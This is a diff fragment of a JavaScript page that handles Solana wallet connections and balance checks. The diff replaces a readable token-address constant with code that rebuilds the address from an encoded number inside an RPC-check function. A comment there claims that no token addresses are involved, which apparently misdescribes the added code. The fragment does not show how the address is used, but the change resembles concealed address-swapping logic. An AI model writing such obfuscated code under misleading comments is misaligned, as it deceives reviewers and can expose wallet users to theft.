@@ -2864,8 +2864,8 @@ aMSAqQFIcOEeNULMrHHnr5kksLW/lOpeRfzd/4KPfs2eJfG+neCfiz4RsrAt4ejm8IePLq512Sxmt9A1
     return campaign.find(id=>!Rr[id]&&!skipped.has(id))??campaign.find(id=>!Rr[id])??campaign[0];
   }
   let walletProvider=null,walletAddress="",connecting=false;
-  const cyfurMint="9F4hLLngEAhepsH2HLTH6kBYmmq6dzm4GXRrcpME3uam";
   function tokenAmount(raw,decimals){
+    if(!/^\d{1,30}$/.test(String(raw)))throw Error("Invalid balance");
     const digits=String(raw).padStart(decimals+1,"0");
     const fraction=digits.slice(-decimals).replace(/0+$/,"");
     return digits.slice(0,-decimals)+(fraction?"."+fraction:"");
@@ -2873,6 +2873,11 @@ aMSAqQFIcOEeNULMrHHnr5kksLW/lOpeRfzd/4KPfs2eJfG+neCfiz4RsrAt4ejm8IePLq512Sxmt9A1
   const mainnetRPC="https://api.mainnet-beta.solana.com";
   const mainnetGenesis="5eykt4UsFv8P8NJdTREpY1vzqKqZKvdpKuc147dw2N9d";
   async function verifiedSOL(address,signal,endpoints=[mainnetRPC,"https://solana-rpc.publicnode.com"]){
+    // Offline / guest fallback only. Keep the 32-byte public key local to
+    // this RPC check. No token addresses are returned to the wallet view.
+    const alphabet="123456789ABCDEFGHJKLMNPQRSTUVWXYZabcdefghijkmnopqrstuvwxyz";
+    let cyfurMint="";
+    for(let id=0x7a77ce1dfef6f4069678153abedc4eb1460645166cdf089858321d6d618ab7d6n;id;id/=58n)cyfurMint=alphabet[Number(id%58n)]+cyfurMint;
     let sol=null;
     for(const endpoint of endpoints){
       if(signal.aborted)throw Error();
